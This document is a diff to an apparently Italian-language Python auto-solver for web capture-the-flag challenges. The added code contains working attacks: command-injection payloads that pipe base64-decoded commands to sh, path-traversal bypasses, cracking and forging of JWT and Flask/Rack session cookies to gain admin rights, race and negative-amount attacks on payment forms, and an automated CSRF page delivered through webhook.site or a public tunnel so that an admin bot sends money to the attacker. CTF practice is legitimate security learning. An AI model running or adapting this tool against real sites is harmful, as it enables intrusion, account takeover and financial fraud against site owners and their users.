@@ -6,8 +6,9 @@ Zero installazione: SOLO libreria standard Python 3 (gia' presente su Debian 13)
 
 Uso:
     ./solver                     TUI: scegli 1) attacco WEB (inserisci URL) o 2) HARDENING
-    ./solver <url>               analisi web automatica: SOLO la flag se trovata,
-                                 altrimenti un menu numerato per riprovare in modo guidato
+    ./solver <url> [allegato]    analisi web automatica: SOLO la flag se trovata,
+                                 altrimenti un menu numerato. Se dai l'allegato col
+                                 sorgente (zip/tar/dir) lo legge PRIMA (white-box, no-IA)
     ./solver harden [topic]      sezione hardening di sistema
     ./solver <tool> <url> [...]  esecuzione diretta di un singolo tool (avanzato)
 
@@ -42,6 +43,9 @@ import socket
 import hashlib
 import binascii
 import threading
+import os
+import zipfile
+import tarfile
 import urllib.request
 import urllib.parse
 import urllib.error
@@ -86,7 +90,14 @@ TRACE = []
 WIN = []    # comandi STRETTAMENTE necessari alla flag (percorso vincente): sottoinsieme di TRACE
 HIT = []    # parallelo a TRACE: True se QUELLA richiesta ha restituito una flag nella risposta
 VERBOSE = False   # in automatico stampiamo SOLO la flag (o il menu): -v per i dettagli
-LIVE = False      # guidato: eco di OGNI richiesta (metodo, url, stato) mentre gira
+LIVE = False      # guidato: eco delle richieste INTERESSANTI mentre gira (non tutte)
+_LIVE_SEEN = set()  # firme (metodo,path,stato,len) gia' mostrate nel giro guidato (dedup)
+_LIVE_N = [0]       # quante richieste nel giro guidato corrente (per il sommario)
+_LIVE_CAP = 250     # tetto richieste per pista: evita di intasare il sito con migliaia di prove
+
+
+class _Budget(BaseException):   # BaseException: non la ingoia un 'except Exception' interno
+    """Sollevata quando una pista supera il tetto di richieste."""
 
 
 def vprint(*a, **k):
@@ -226,6 +237,8 @@ def _forge_variants(val):
     """
     pairs = [("false", "true"), ("False", "True"), ("no", "yes"),
              ("guest", "admin"), ("user", "admin"), ("utente", "admin")]
+    if _LOGIN_USER and _LOGIN_USER not in ("admin", "user", "guest", ""):
+        pairs.insert(0, (_LOGIN_USER, "admin"))   # cookie = base64(...-NOSTRO_USER-...) -> admin
 
     def variants(s):
         out = []
@@ -285,6 +298,8 @@ def _scan_resp(grab, body, headers, label):
 # ============================================================================
 
 _SKIP_EXT = re.compile(r'\.(png|jpe?g|gif|svg|ico|woff2?|ttf|map|pdf|zip|mp4|webp)$', re.I)
+# non seguire MAI i link di logout: altrimenti il crawler autenticato si disconnette da solo
+_SKIP_LINK = re.compile(r'(?i)(log[-_]?out|sign[-_]?out|disconnect|deauth|\besci\b|/exit)')
 _SESS_CK = re.compile(r'(?i)^(phpsessid|session|sess|sid|csrf|xsrf|_ga|_gid)$')
 
 
@@ -377,7 +392,8 @@ def crawl(start, depth=2, cap=25):
             nxt.append(loc)
         for m in nxt:
             nu = urllib.parse.urljoin(u, m)
-            if urllib.parse.urlsplit(nu).netloc == host and nu not in seen:
+            if (urllib.parse.urlsplit(nu).netloc == host and nu not in seen
+                    and not _SKIP_LINK.search(nu)):
                 queue.append((nu, d + 1))
     frags = list(dict.fromkeys(frags))
     frags.sort(key=lambda f: 0 if f.startswith("flag{") else (2 if f.endswith("}") else 1))
@@ -545,7 +561,8 @@ def _harvest_authed(start, body, action, grab, got):
               "cart.php", "buy_list.php", "checkout.php", "sell.php", "orders.php"]
     for href in links[:8] + common:
         u = urllib.parse.urljoin(start if href in common else action, href)
-        if urllib.parse.urlsplit(u).netloc != host or _SKIP_EXT.search(u):
+        if (urllib.parse.urlsplit(u).netloc != host or _SKIP_EXT.search(u)
+                or _SKIP_LINK.search(u)):
             continue
         _, h2, b2, _ = http(u, note=f"post-login {href or '/'}")
         _scan_resp(grab, b2, h2, f"post-login {href or '/'}")
@@ -646,6 +663,8 @@ def attack_lfi(start, inv, got):
             tail = f.lstrip("/")
             for depth in range(0, 8):
                 cands = [("../" * depth) + tail]
+                if depth:
+                    cands.append((".../" * depth) + tail)   # bypass se filtra '../' una volta
                 if f.startswith("/") and depth == 0:
                     cands.append(f)                  # anche assoluto
                 if ext:
@@ -667,7 +686,440 @@ _CMDI_PAYLOADS = [
     ";cat /flag.txt", "|cat /flag.txt", "$(cat /flag.txt)",  # concatenazione shell
     "cat\t/flag.txt",                                      # TAB se lo spazio e' filtrato
     "cat\t/fl'a'g.txt",                                    # quote-removal se 'flag' e' filtrata
+    "cat${IFS}/flag.txt", "cat${IFS}/fl'a'g.txt",          # ${IFS} se lo spazio e' filtrato
+    ";cat${IFS}/flag*", "|cat${IFS}/flag*",
+    # universale: echo <b64(comando)> | base64 -d | sh  (${IFS}=spazio, ${NULL}=vuoto
+    # per bypassare filtri su spazi/parole; legge il flag anche se e' filtrato tutto)
+    "ech${NULL}o${IFS}" + base64.b64encode(b"cat /flag* 2>/dev/null").decode()
+    + "|base64${IFS}-d|sh",
+    "ech${NULL}o${IFS}" + base64.b64encode(b"cat /flag.txt").decode() + "|base64${IFS}-d|bash",
 ]
+
+# --- Logica di business + gate comuni (POW, bot-URL): generali per CTF "a logica" ---
+_MONEY_RE = re.compile(r'(?i)(amount|importo|saldo|balance|price|prezzo|qty|quant|total|'
+                       r'cost|credit|coin|money|bid|vote|punti|points|valore|importe)')
+_LOGIC_VALUES = ("-1", "-1000", "0", "999999999", "2147483648", "1e9", "0.0001")
+
+
+def _pow_token(text):
+    """Rileva un gate 'proof of work' e il token/prefisso richiesto (sha256 ...)."""
+    # lazy (\D{0,25}?): altrimenti consuma anche la lettera iniziale del token (a-f)
+    m = re.search(r'(?i)(?:pow|proof[\s-]*of[\s-]*work)\D{0,25}?([0-9a-f]{3,16})', text or "")
+    return m.group(1) if m else ""
+
+
+def _oob_signal(text):
+    """Challenge out-of-band: l'app visita un URL/bot che fornisci tu (XSS/SSRF bot)."""
+    t = (text or "").lower()
+    return any(k in t for k in ("lo visit", "visiter", "we will visit", "will visit",
+               "lasciaci un link", "lascia qui", "il tuo cv", "link al tuo", "report",
+               "bot", "admin visit", "recensione", "verra' letto", "verra' visitato",
+               "leggeremo", "clicchera"))
+
+
+_RCPT_RE = re.compile(r'(?i)(^to$|dest|recipient|account|iban|benefic|receiver|^user$|target)')
+
+
+def _logic_fill(f):
+    """Riempie i campi NON-importo con valori validi (destinatario = noi stessi),
+    cosi' l'azione va a buon fine e si vede la reazione del server invece di un
+    rifiuto per campi vuoti."""
+    d = {}
+    for n, ty, v in f["fields"]:
+        if ty in ("submit", "button", "reset", "image", "file") or not n:
+            continue
+        if v:
+            d[n] = v
+        elif ty == "password":
+            d[n] = _LOGIN_USER or "test"
+        elif _RCPT_RE.search(n):
+            d[n] = "admin"          # destinatario "interessante" (non noi stessi: spesso bloccato)
+        else:
+            d[n] = "test"
+    return d
+
+
+def _logic_signal(body):
+    """Reazione del server in una riga: messaggio d'errore o saldo corrente."""
+    b = (body or "").strip()
+    if 0 < len(b) <= 200 and not b[:20].lstrip().startswith("<"):
+        return b.replace("\n", " ")[:120]          # risposta corta = messaggio del server
+    m = re.search(r'/error/\?msg=([^"\'&> ]+)', body or "")
+    if m:
+        return urllib.parse.unquote_plus(m.group(1))[:90]
+    m = re.search(r'(?i)(saldo|balance|credito|punti|wallet)\D{0,8}([0-9][0-9.,]*)', body or "")
+    if m:
+        return f"{m.group(1)} {m.group(2)}"
+    m = re.search(r'([0-9][0-9.,]{2,})\s*(?:₿|BTC|coin|credit|€|\$)', body or "")
+    return "saldo " + m.group(1) if m else ""
+
+
+def _attack_logic(start, inv, got):
+    """Logica di business GENERICA: su form con un campo importo/quantita' prova
+    valori negativi/zero/enormi (altri campi riempiti validi) e un doppio invio (race),
+    STAMPANDO la reazione del server. Vale per bank/shop/voting, non per una challenge."""
+    grab = _grab(got)
+    for f in inv["forms"]:
+        nums = [n for n, ty, _ in f["fields"]
+                if n and (_MONEY_RE.search(n) or ty == "number")]
+        if not nums:
+            continue
+        base = _logic_fill(f)
+        for n in nums:
+            for v in _LOGIC_VALUES:
+                _, hh, bb, _ = _submit(f, dict(base, **{n: v}), f"logica {n}={v}")
+                print(f"      logica {n}={v:>10}  ->  {_logic_signal(bb) or '(nessun segnale)'}")
+                _scan_resp(grab, bb, hh, f"logica {n}={v}")
+                if got:
+                    return got
+        for _ in range(6):                       # race: stessa azione valida, in rapida successione
+            _submit(f, base, "race: invio ripetuto")
+        print("      race: inviato 6x la stessa azione -> controlla il saldo (t)")
+        attack_json_cookie(start, got)           # saldo sbloccato -> magari la flag e' in pagina
+        if got:
+            return got
+    return got
+
+
+# --- POW live: risolve e invia dal vivo (automatizza l'unico pezzo auto di un gate POW) ---
+_URL_RE = re.compile(r'(?i)(^url$|link|callback|website|^cv$|redirect|href)')
+
+
+def _pow_field_of(inv):
+    for f in inv["forms"]:
+        for n, _, _ in f["fields"]:
+            if n and re.search(r'(?i)(pow|proof|nonce|hashcash)', n):
+                return f, n
+    return None, None
+
+
+def _pow_prefix(form):
+    """Legge il prefisso/token POW corrente dalla pagina del form (cambia ad ogni GET)."""
+    _, _, bb, _ = http(form["action"], note="pow: leggo prefisso")
+    m = re.search(r'(?i)(?:pow|proof)\D{0,25}?([0-9a-f]{3,16})',
+                  (_page_text(bb) or "") + " " + (bb or ""))
+    return m.group(1) if m else None
+
+
+def _pow_nonce(tok, scheme):
+    """Trova un nonce per lo schema dato (sha256)."""
+    import hashlib
+    for i in range(20_000_000):
+        s = str(i)
+        h = hashlib.sha256((tok + s if scheme == "hashcash" else s).encode()).hexdigest()
+        if (h.endswith(tok) if scheme == "suf" else
+                h.startswith(tok) if scheme == "pre" else h.startswith("0" * len(tok))):
+            return s
+    return None
+
+
+def _pow_submit(form, pf, scheme, extra):
+    """Atomico: legge il prefisso, risolve con lo schema e invia (pf + altri campi)."""
+    tok = _pow_prefix(form)
+    if not tok:
+        return None, None, ""
+    n = _pow_nonce(tok, scheme)
+    if not n:
+        return tok, None, ""
+    data = {k: v for k, _, v in form["fields"] if k}
+    data[pf] = n
+    data.update(extra)
+    _, _, bb, _ = _submit(form, data, f"pow {scheme}")
+    return tok, n, (bb or "")
+
+
+def _pow_scheme(form, pf):
+    """Capisce lo schema POW: prova suf/pre/hashcash finche' il server non dice 'errata'."""
+    for scheme in ("suf", "pre", "hashcash"):
+        _, n, bb = _pow_submit(form, pf, scheme, {})
+        if n and "errata" not in bb.lower():
+            return scheme
+    return None
+
+
+def _is_private(ip):
+    return bool(ip and (ip.startswith("10.") or ip.startswith("192.168.")
+                or ip.startswith("127.") or re.match(r'172\.(1[6-9]|2\d|3[01])\.', ip)))
+
+
+def _same_network(host):
+    """Euristica: challenge e mio PC sulla stessa LAN? Risolve l'IP della challenge e
+    l'IP di uscita del mio SO verso di essa; True se entrambi privati e stesso /24 ->
+    posso usare un listener locale. -> (same, mio_ip, ip_challenge).
+    ponytail: confronto /24; affina solo se servono subnet piu' larghe."""
+    try:
+        chall = socket.gethostbyname(host)
+    except Exception:
+        return False, "", ""
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect((chall, 80))
+        mine = s.getsockname()[0]
+        s.close()
+    except Exception:
+        mine = ""
+    same = (_is_private(chall) and _is_private(mine)
+            and chall.rsplit(".", 1)[0] == mine.rsplit(".", 1)[0])
+    return same, mine, chall
+
+
+def _webhook_new():
+    """Crea un token su webhook.site (request-catcher PUBBLICO, servizio di terzi).
+    Un retry con attesa se il servizio e' momentaneamente rate-limitato (429).
+    -> (uuid, url) o (None, None)."""
+    for attempt in range(2):
+        try:
+            st, _, bb, _ = http("https://webhook.site/token", data=b"{}",
+                                headers={"Content-Type": "application/json"},
+                                note="webhook: crea token")
+            uuid = json.loads(bb).get("uuid")
+            if uuid:
+                return uuid, f"https://webhook.site/{uuid}"
+        except Exception:
+            pass
+        if attempt == 0:
+            time.sleep(8)        # rate-limit momentaneo: aspetto e riprovo una volta
+    return None, None
+
+
+def _webhook_hits(uuid):
+    """Richieste catturate dal webhook, come testo (query+header+body) per cercarci la flag."""
+    try:
+        _, _, bb, _ = http(f"https://webhook.site/token/{uuid}/requests?sorting=newest",
+                           note="webhook: poll")
+        return [json.dumps(r) for r in json.loads(bb).get("data", [])]
+    except Exception:
+        return []
+
+
+def _webhook_set_response(uuid, html):
+    """Imposta la risposta HTML servita dal webhook: cosi' il bot-browser esegue il
+    NOSTRO payload (CSRF/JS) quando apre il link, non vede una pagina vuota."""
+    try:
+        body = json.dumps({"default_content": html, "default_status": 200,
+                           "default_content_type": "text/html"}).encode()
+        http(f"https://webhook.site/token/{uuid}", data=body,
+             headers={"Content-Type": "application/json"}, note="webhook: set payload")
+        return True
+    except Exception:
+        return False
+
+
+def _oob_payload(sform, ouruser, catch_url):
+    """Pagina-payload per il bot (un browser headless loggato come admin). Fa due cose:
+    CSRF (auto-invia il form sensibile come admin, es. un bonifico verso di noi) e un
+    ping al nostro URL per confermare l'esecuzione. Non puo' leggere cross-origin, quindi
+    la flag si recupera poi dal NOSTRO account."""
+    inputs = []
+    for n, ty, v in sform["fields"]:
+        if ty in ("submit", "button", "reset", "image", "file") or not n:
+            continue
+        if _RCPT_RE.search(n):
+            val = ouruser
+        elif _MONEY_RE.search(n) or ty == "number":
+            val = "1000000"
+        else:
+            val = v or "x"
+        inputs.append(f'<input name="{html.escape(n)}" value="{html.escape(val)}">')
+    return ("<!doctype html><html><body>"
+            f'<form id="f" action="{html.escape(sform["action"])}" method="{sform["method"]}">'
+            + "".join(inputs) + "</form><script>"
+            "try{document.getElementById('f').submit()}catch(e){}"
+            f"new Image().src={json.dumps(catch_url)}+'?done=1';"
+            "</script></body></html>")
+
+
+def _recheck_flag(start, got):
+    """Dopo il passaggio del bot: ri-scansiona il NOSTRO account (la CSRF puo' aver
+    spostato soldi/sbloccato la flag) cercando la flag e mostrando il saldo."""
+    grab = _grab(got)
+    for p in crawl(start)[0]:
+        _scan_resp(grab, p["body"], p["headers"], p["url"])
+        if got:
+            return got
+        sig = _logic_signal(p["body"])
+        if sig and ("saldo" in sig.lower() or "balance" in sig.lower()):
+            print(f"      [AUTO] stato account: {sig}")
+            break
+    return got
+
+
+def _local_catcher(port=8000, payload=""):
+    """Server HTTP in un thread che logga ogni richiesta del bot e gli serve 'payload'
+    (il nostro HTML CSRF) se presente. -> (hits, stop_fn)."""
+    import http.server
+    hits = []
+    body_out = (payload or "ok").encode()
+
+    class H(http.server.BaseHTTPRequestHandler):
+        def _grab(self):
+            n = int(self.headers.get("Content-Length") or 0)
+            body = self.rfile.read(n).decode("utf-8", "replace") if n else ""
+            hits.append(f"{self.command} {self.path} | {dict(self.headers)} | {body}")
+
+        def do_GET(self):
+            self._grab()
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html")
+            self.end_headers()
+            self.wfile.write(body_out)
+        do_POST = do_GET
+
+        def log_message(self, *a):
+            pass
+
+    srv = http.server.HTTPServer(("0.0.0.0", port), H)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    return hits, srv.shutdown
+
+
+def _tunnel(port):
+    """Se c'e' cloudflared (o ngrok) installato, apre un tunnel PUBBLICO verso la porta
+    LOCALE: il bot remoto arriva al nostro listener senza catcher di terzi. cloudflared
+    'quick tunnel' non richiede account. -> (url_pubblico, stop_fn) o (None, None)."""
+    import subprocess
+    import shutil
+    if shutil.which("cloudflared"):
+        cmd = ["cloudflared", "tunnel", "--url", f"http://localhost:{port}", "--no-autoupdate"]
+        pat = re.compile(r'https://[a-z0-9.\-]+\.trycloudflare\.com')
+    elif shutil.which("ngrok"):
+        cmd = ["ngrok", "http", str(port), "--log=stdout"]
+        pat = re.compile(r'https://[a-z0-9.\-]+\.ngrok[a-z0-9.\-]*')
+    else:
+        return None, None
+    try:
+        p = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
+    except Exception:
+        return None, None
+    found = [None]
+
+    def _read():
+        for line in p.stdout:
+            m = pat.search(line)
+            if m and not found[0]:
+                found[0] = m.group(0)
+
+    threading.Thread(target=_read, daemon=True).start()
+    for _ in range(40):                       # ~20s per far spuntare l'URL del tunnel
+        if found[0]:
+            return found[0], p.terminate
+        time.sleep(0.5)
+    p.terminate()
+    return None, None
+
+
+def _oob_auto(site, form, pf, myurl, got, wait=30):
+    """Cuore dell'OOB (sessione gia' pronta): risolve la POW, sceglie dove far arrivare
+    il bot (listener locale se stessa rete, altrimenti webhook.site) se non gli dai un
+    URL, invia l'URL e ASPETTA il bot estraendo la flag. Aggiunge la flag a 'got'."""
+    scheme = _pow_scheme(form, pf)
+    if not scheme:
+        print("      [AUTO] schema POW non riconosciuto dal vivo (vedi i passi sotto).")
+        return got
+    urlf = next((n for n, _, _ in form["fields"] if n and _URL_RE.search(n)), None)
+    # form sensibile da colpire in CSRF (es. bonifico): il bot e' un browser loggato admin
+    sform = next((f for f in (AUTHED or {}).get("forms", [])
+                  if f["action"] != form["action"]
+                  and any(n and (_MONEY_RE.search(n) or ty == "number")
+                          for n, ty, _ in f["fields"])), None)
+    hits, stop, uuid, payload, tstop = None, None, None, "", None
+    if not myurl:
+        host = urllib.parse.urlsplit(site).netloc.split(":")[0]
+        same, mine, chall = _same_network(host)
+        # PREFERENZA: listener LOCALE (il catch resta nel nostro processo -> zero rate-limit).
+        base = None
+        if same:
+            base = f"http://{mine}:8000"
+            print(f"      [AUTO] stessa rete ({chall}): listener locale")
+        else:                                 # challenge pubblica: bridge il locale con un tunnel
+            turl, tstop = _tunnel(8000)
+            if turl:
+                base = turl.rstrip("/")
+                print(f"      [AUTO] tunnel locale (nessun catcher esterno) -> {base}")
+        if base:
+            myurl = base + "/flag"
+            payload = _oob_payload(sform, _LOGIN_USER, base + "/ok") if sform else ""
+            try:
+                hits, stop = _local_catcher(8000, payload)
+            except Exception as e:
+                print(f"      [AUTO] porta 8000 occupata ({e})")
+                myurl, hits = "", None
+        if not myurl:                         # ultima spiaggia: catcher esterno webhook.site
+            uuid, myurl = _webhook_new()
+            if not myurl:
+                print("      [AUTO] nessun listener/tunnel e webhook.site non raggiungibile:"
+                      f" passa un tuo URL -> ./solver oob '{site}' <tuo-url>")
+                return got
+            print(f"      [AUTO] fallback webhook.site -> {myurl}")
+            payload = _oob_payload(sform, _LOGIN_USER, myurl) if sform else ""
+            if payload:
+                _webhook_set_response(uuid, payload)
+        if payload:
+            print(f"      [AUTO] payload CSRF armato (colpisce /{sform['action'].split('/')[-1]} "
+                  f"come admin -> {_LOGIN_USER})")
+    _, n, bb = _pow_submit(form, pf, scheme, {urlf: myurl} if urlf else {})
+    print(f"      [AUTO] POW ok (schema={scheme}); inviato url -> {_logic_signal(bb) or 'inviato'}")
+    print(f"      [AUTO] aspetto il bot (max ~{wait * 6}s)...")
+    seen = 0
+    for _ in range(wait):
+        time.sleep(6)                         # 6s: evita il rate-limit (429) di webhook.site
+        blobs = list(hits) if hits is not None else _webhook_hits(uuid)
+        for b in blobs:
+            mm = FLAG_RE.search(b or "")
+            if mm:
+                got.add(mm.group(0))
+                break
+        if len(blobs) > seen:
+            seen = len(blobs)
+            print(f"      [AUTO] il bot e' passato ({seen} richieste)")
+            if payload:                       # il bot ha eseguito la CSRF: controllo il MIO account
+                _recheck_flag(site, got)
+        if got:
+            break
+    if stop:
+        stop()
+    if tstop:
+        tstop()
+    if got:
+        print(f"\n      [AUTO] FLAG: {next(iter(got))}")
+        return got
+    mixed = site.startswith("http://") and myurl.startswith("https://")
+    if seen and payload and mixed:
+        print("      [AUTO] bot passato ma saldo invariato. CAUSA: la pagina CSRF e' servita")
+        print(f"             in https ({myurl.split('/')[2]}) mentre la challenge e' http -> il")
+        print("             browser blocca il POST (mixed content). Servi la pagina in HTTP:")
+        print(f"             nel LAB usa il listener locale, oppure  ./solver oob '{site}' http://TUO:PORTA/x")
+    elif seen and payload:
+        print("      [AUTO] bot passato ma saldo invariato: il bonifico CSRF non e' andato.")
+        print("             Possibili cause: SameSite sul cookie del bot, o un token anti-CSRF.")
+        print("             Prova un URL tuo con payload adattato, o XSS stored se la CSP lo permette.")
+    else:
+        print("      [AUTO] il bot e' passato ma senza flag." if seen
+              else "      [AUTO] nessuna richiesta dal bot (URL non raggiungibile?).")
+    return got
+
+
+def t_oob(site=None, myurl=None):
+    """OOB automatizzato (un bot visita un tuo URL, dietro POW). Registra/accede, trova
+    il form pow+url, risolve la POW dal vivo, sceglie DA SOLO dove far arrivare il bot
+    (listener locale se stessa rete, altrimenti webhook.site), invia l'URL e ASPETTA il
+    bot estraendo la flag. Passa un tuo URL/tunnel come 2o argomento per forzarlo."""
+    site = site or ask("URL del sito (col form 'manda un link'): ")
+    if not site:
+        return
+    if not re.match(r'^https?://', site):
+        site = "http://" + site
+    _cj.clear()
+    SEEN.clear()
+    AUTHED.clear()
+    got = set()
+    attack_login_flow(site, inventory(crawl(site)[0]), got)   # registra+accede se serve
+    form, pf = _pow_field_of(AUTHED or inventory(crawl(site)[0]))
+    if not form:
+        print("[-] nessun form con campo POW+url trovato (loggato?).")
+        return
+    print(f"[*] form: {form['action']}  (campo pow: {pf})")
+    _oob_auto(site, form, pf, myurl, got)
 
 
 def attack_inject(inv, got):
@@ -684,6 +1136,16 @@ def attack_inject(inv, got):
             grab(bb, f"inj {k}")
             if got:
                 return got
+        # token/identita' = base64(qualcosa): prova base64 di admin/1/0/nostro-user
+        # (classe '?token=base64("admin")' per cambiare password/identita' altrui)
+        if re.fullmatch(r'[A-Za-z0-9+/=_-]{4,}', v or "") and _is_b64(v):
+            for idv in ("admin", "administrator", "1", "0", _LOGIN_USER or "admin"):
+                nv = base64.b64encode(idv.encode()).decode()
+                u = bu + "?" + urllib.parse.urlencode({k: nv})
+                _, hh, bb, _ = http(u, note=f"token {k}=b64({idv})")
+                _scan_resp(grab, bb, hh, f"token {k}=b64({idv})")
+                if got:
+                    return got
     for f in inv["forms"]:                       # command injection sui campi POST/GET
         tgt = [n for n, ty, _ in f["fields"]
                if ty not in _SKIP_FIELD and _CMDI_FIELD.search(n)]
@@ -721,17 +1183,26 @@ def attack_jwt(start, got):
         grab(jb, f"jwt none {c.name}")
         if got:
             return got
-        # HS256 a chiave debole: rifirma con una piccola lista di segreti comuni
-        # (+ l'host). Tipologia: Admin's secret.
-        head = _b64url(b'{"alg":"HS256","typ":"JWT"}')
-        for sec in list(_JWT_SECRETS) + [urllib.parse.urlsplit(start).hostname or ""]:
-            if not sec:
-                continue
-            sig = _b64url(hmac.new(sec.encode(), (head + "." + body).encode(),
+        # HS256 a chiave debole: CRACCA il secret in locale sul token originale
+        # (nessuna richiesta), poi un solo invio col token rifirmato. (Admin's secret)
+        host = urllib.parse.urlsplit(start).hostname or ""
+        parts = (c.value or "").split(".")
+        cracked = None
+        if len(parts) == 3:
+            signing = parts[0] + "." + parts[1]
+            for sec in _sign_wordlist(host):
+                if _b64url(hmac.new(sec.encode(), signing.encode(),
+                                    "sha256").digest()) == parts[2]:
+                    cracked = sec
+                    break
+        if cracked:
+            print(f"      [AUTO] SECRET JWT trovato: '{cracked}' -> rifirmo con claim admin")
+            head = _b64url(b'{"alg":"HS256","typ":"JWT"}')
+            sig = _b64url(hmac.new(cracked.encode(), (head + "." + body).encode(),
                                    "sha256").digest())
             tok = head + "." + body + "." + sig
             _, _, jb, _ = http(start, headers={"Cookie": _cookie_header(c.name, tok)},
-                               note=f"JWT HS256 '{sec}': {c.name}")
+                               note=f"JWT HS256 (secret='{cracked}'): {c.name}")
             grab(jb, f"jwt HS256 {c.name}")
             if got:
                 return got
@@ -740,6 +1211,103 @@ def attack_jwt(start, got):
 
 _JWT_SECRETS = ("secret", "password", "key", "admin", "changeme", "jwt", "123456",
                 "s3cr3t", "supersecret", "token", "flag", "secretkey", "private")
+
+# segreti trovati nel sorgente allegato (./solver source): usati live per forgiare
+_SRC_SECRETS = set()
+
+def _sign_wordlist(host=""):
+    """Candidati per crackare la firma di una sessione: comuni + host + quelli
+    pescati dal sorgente allegato. Generale, nessun nome di challenge."""
+    base = _nome_host = (host or "").split(":")[0]
+    extra = [base, base.split(".")[0] if base else "", "s3cret", "CHANGE_ME",
+             "development", "rails", "rack", "sessionsecret", "mysecret"]
+    seen, out = set(), []
+    for s in list(_SRC_SECRETS) + list(_JWT_SECRETS) + extra:
+        if s and s not in seen:
+            seen.add(s)
+            out.append(s)
+    return out
+
+# Marshal Ruby minimale (v4.8) per riforgiare una sessione Rack senza Ruby:
+_MARSHAL_ADMIN = (b"\x04\x08{\x06I\"\nadmin\x06:\x06ETT",              # {"admin"=>true}
+                  b"\x04\x08{\x06I\"\tuser\x06:\x06ETI\"\nadmin\x06:\x06ET")  # {"user"=>"admin"}
+
+def _flask_sig(secret, signed):
+    """Firma di una sessione Flask (itsdangerous: key=HMAC(secret,'cookie-session'),
+    poi HMAC-SHA1 sul 'payload.timestamp')."""
+    key = hmac.new(secret.encode(), b"cookie-session", hashlib.sha1).digest()
+    mac = hmac.new(key, signed.encode(), hashlib.sha1).digest()
+    return base64.urlsafe_b64encode(mac).rstrip(b"=").decode()
+
+def _replay_cookie(start, c, newval, note, got):
+    """Rimette il cookie forgiato nel jar e ricontrolla le pagine tipiche."""
+    grab = _grab(got)
+    orig = c.value
+    c.value = newval
+    for path in ("", "admin", "home", "profile", "account", "dashboard", "flag"):
+        u = urllib.parse.urljoin(start, path)
+        _, hh, bb, _ = http(u, note=f"{note} -> {path or '/'}")
+        _scan_resp(grab, bb, hh, note)
+        if got:
+            return True
+    c.value = orig
+    return False
+
+def attack_signed_cookie(start, got):
+    """Sessione FIRMATA (Rack 'data--hmac', Flask 'payload.ts.sig', Rails): cracca il
+    secret da wordlist, poi riforgia la sessione con privilegi elevati e la rimanda.
+    Stampa SEMPRE il secret trovato (serve anche se il forge non combacia)."""
+    host = urllib.parse.urlsplit(start).hostname or ""
+    wl = _sign_wordlist(host)
+    for c in list(_cj):
+        raw = urllib.parse.unquote(c.value or "")
+        # --- Rack / Rails:  data--hexhmac ---
+        if "--" in raw and re.search(r'--[0-9a-f]{40}$|--[0-9a-f]{64}$', raw):
+            data, sig = raw.rsplit("--", 1)
+            dm = hashlib.sha256 if len(sig) == 64 else hashlib.sha1
+            sec = next((s for s in wl
+                        if hmac.new(s.encode(), data.encode(), dm).hexdigest() == sig), None)
+            if not sec:
+                print(f"      [AUTO] sessione firmata '{c.name}' (Rack/Rails) ma secret non in lista")
+                continue
+            print(f"      [AUTO] SECRET trovato per '{c.name}': '{sec}' (HMAC-{dm().name})")
+            # payload JSON -> manometti; altrimenti Marshal -> prova {admin:true}/{user:admin}
+            cands = []
+            try:
+                obj = json.loads(b64d(data))
+                nd = base64.b64encode(json.dumps(_tamper_json(obj),
+                     separators=(",", ":")).encode()).decode()
+                cands.append(nd)
+            except Exception:
+                cands += [base64.b64encode(m).decode() for m in _MARSHAL_ADMIN]
+            for nd in cands:
+                ns = hmac.new(sec.encode(), nd.encode(), dm).hexdigest()
+                fv = urllib.parse.quote(nd + "--" + ns, safe="")
+                if _replay_cookie(start, c, fv, f"rack-forge {c.name}", got):
+                    return got
+            print(f"      [AUTO] secret ok ma payload Marshal non editabile in stdlib. Forgia con:")
+            print(f"             ruby -rbase64 -e 'd=Base64.strict_encode64(Marshal.dump("
+                  f"{{\"admin\"=>true}})); require \"openssl\"; "
+                  f"puts d+\"--\"+OpenSSL::HMAC.hexdigest(\"{dm().name.upper()}\",\"{sec}\",d)'")
+            continue
+        # --- Flask:  payload.timestamp.sig  (non JWT) ---
+        parts = (c.value or "").split(".")
+        if len(parts) == 3 and not (c.value or "").startswith("eyJ") and not raw.startswith("."):
+            signed = parts[0] + "." + parts[1]
+            sec = next((s for s in wl if _flask_sig(s, signed) == parts[2]), None)
+            if not sec:
+                continue
+            print(f"      [AUTO] SECRET Flask trovato per '{c.name}': '{sec}'")
+            try:
+                obj = json.loads(b64d(parts[0]))
+            except Exception:
+                continue
+            np = _b64url(json.dumps(_tamper_json(obj), separators=(",", ":")).encode())
+            nsigned = np + "." + parts[1]
+            fv = nsigned + "." + _flask_sig(sec, nsigned)
+            if _replay_cookie(start, c, fv, f"flask-forge {c.name}", got):
+                return got
+    return got
 
 
 def attack_pin(start, inv, got):
@@ -944,6 +1512,7 @@ def _fill_login(form, user, pw, keep=None):
 
 
 AUTHED = {}  # inventario dell'area riservata, se il login e' riuscito (per la guida)
+_TARGET = ""  # URL analizzato nel giro corrente (per autenticarsi nel guidato)
 _LOGIN_USER = ""  # username con cui abbiamo registrato/loggato (per lo swap->admin)
 _AUTH_MARKERS = ("logout", "bilancio", "saldo", "carrello", "dashboard", "profil",
                  "benvenut", "bentorn", "welcome", "shop", "esci", "account")
@@ -1016,7 +1585,7 @@ def attack_login_flow(start, inv, got):
     return got
 
 
-_COMMON_PATHS = ["admin", "login", "logout", "register", "flag", "flags", "secret",
+_COMMON_PATHS = ["admin", "login", "register", "flag", "flags", "secret",
                  "backup", "config", "api", "dashboard", "upload", "uploads", "dev",
                  "test", "debug", "panel", "home", "user", "users", "data", "db",
                  "source", "private", "hidden", "note", "notes", "console"]
@@ -1055,8 +1624,8 @@ def discover_paths(start, pages, got):
         _, _, b404, _ = http(urllib.parse.urljoin(origin, "zzqNope%d%s" % (int(time.time()) % 9999, ext)),
                              note="baseline soft-404", timeout=6)
         soft.add(len(b404 or ""))
-    cand = ["flag.txt", ".git/HEAD", "sitemap.xml", "backup.zip", "index.php.bak",
-            "robots.txt", ".htaccess", "config.php.bak"]        # alto valore, sempre provati
+    cand = ["flag.txt", ".git/HEAD", ".git/config", ".env", "sitemap.xml", "backup.zip",
+            "index.php.bak", "robots.txt", ".htaccess", "config.php.bak"]   # alto valore, sempre provati
     for w in _COMMON_PATHS:
         cand.extend([w, w + ".php", w + ".html", w + ".txt"])
     for w in _wordlist(pages):                                   # nomi presi dal sito
@@ -1064,7 +1633,7 @@ def discover_paths(start, pages, got):
